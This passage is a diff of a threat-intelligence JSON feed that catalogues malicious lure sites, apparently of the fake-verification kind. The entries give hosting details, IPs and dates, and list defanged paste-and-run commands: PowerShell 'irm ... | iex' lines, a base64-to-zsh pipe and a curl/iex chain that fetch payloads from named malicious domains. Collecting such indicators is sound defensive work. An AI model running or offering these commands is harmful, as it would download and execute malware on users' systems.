+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://yigilca-haber.com.tr/",
+   "brand": null,
+   "product": null,
+   "hosting": "Cloudflare (proxied)",
+   "dns": "Cloudflare",
+   "ip": "188.114.97.3",
+   "asn": "AS13335",
+   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+   "country": null,
+   "ips": [
+    {
+     "ip": "188.114.97.3",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-11-26",
+     "last_seen": "2026-12-08"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "yigilca-haber.com.tr",
+     "status": "online",
+     "first_seen": "2026-11-26",
+     "last_seen": "2026-12-08"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "irm 'hxxps[:]//mnhgrefgfbgn[.]website/LbC5ftr0R3hiB3xj=[id]' | iex;",
+    "echo '[encoded]' | base64 -d | zsh",
+    "cmd /c \"curl -sL hxxps[:]//worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit"
+   ],
+   "connects_to": [
+    "mnhgrefgfbgn.website",
+    "entitlementcheck.pro",
+    "worktogetherr.com",
+    "ocaoaooaevcian.com",
+    "browse-login.info"
+   ],
+   "lure_from": []
   },
   {
    "indicator": "yigilca-haber.cyou",
@@ -338594,10 +338864,12 @@
    "actor": null,
    "actor_link": null,
    "commands": [
+    "irm 'hxxps[:]//mnhgrefgfbgn[.]website/kym5ze3LAyX-xgoE=[id]' | iex;",
     "irm 'hxxps[:]//cloudfire[.]cfd/-RGWnwUHb8RBrjT7=[id]' | iex;",
     "irm 'browse-login[.]info/[id]'|iex"
    ],
    "connects_to": [
+    "mnhgrefgfbgn.website",
     "cloudfire.cfd",
     "browse-login.info"
    ],
